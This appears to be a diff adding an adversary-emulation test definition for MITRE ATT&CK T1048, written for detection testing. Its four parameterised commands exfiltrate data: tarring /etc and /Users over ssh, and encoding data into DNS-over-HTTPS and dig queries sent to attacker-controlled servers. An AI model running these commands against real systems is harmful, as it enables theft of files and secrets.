@@ -1,0 +1,31 @@
+{
+  "ID": "T1048",
+  "Title": "Exfiltration Over Alternative Protocol",
+  "Description": "This technique exfiltrates data using a protocol other than the existing command-and-control channel, such as SSH, DNS, or other application-layer protocols.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltration Over Alternative Protocol - SSH",
+      "auto_generated_guid": "f6786cc8-beda-4915-a4d6-ac2f193bb988",
+      "description": "Uses ssh to remotely tar a directory and pull the resulting archive back to the local host.",
+      "command": "ssh #{domain} \"(cd /etc && tar -zcvf - *)\" > ./etc.tar.gz"
+    },
+    {
+      "title": "Exfiltration Over Alternative Protocol - SSH",
+      "auto_generated_guid": "7c3cb337-35ae-4d06-bf03-3032ed2ec268",
+      "description": "Tars and password-encrypts a local directory, then pipes it over ssh to a remote host.",
+      "command": "tar czpf - /Users/* | openssl des3 -salt -pass #{password} | ssh #{user_name}@#{domain} 'cat > /Users.tar.gz.enc'"
+    },
+    {
+      "title": "DNSExfiltration (doh)",
+      "auto_generated_guid": "c943d285-ada3-45ca-b3aa-7cd6500c6a48",
+      "description": "Uses the DNSExfiltrator PowerShell tool to exfiltrate a file over DNS-over-HTTPS requests to an attacker-controlled domain.",
+      "command": "Import-Module \"#{ps_module}\"\nInvoke-DNSExfiltrator -i \"#{ps_module}\" -d #{domain} -p #{password} -doh #{doh} -t #{time} #{encoding}"
+    },
+    {
+      "title": "Exfiltrate Data using DNS Queries via dig",
+      "auto_generated_guid": "a27916da-05f2-4316-a3ee-feec67a437be",
+      "description": "Base64-encodes secret data and exfiltrates it as a DNS query subdomain using dig against an attacker-controlled DNS server.",
+      "command": "dig @#{attacker_dns_server} -p #{dns_port} $(echo \"#{secret_info}\" | base64).google.com"
+    }
+  ]
+}
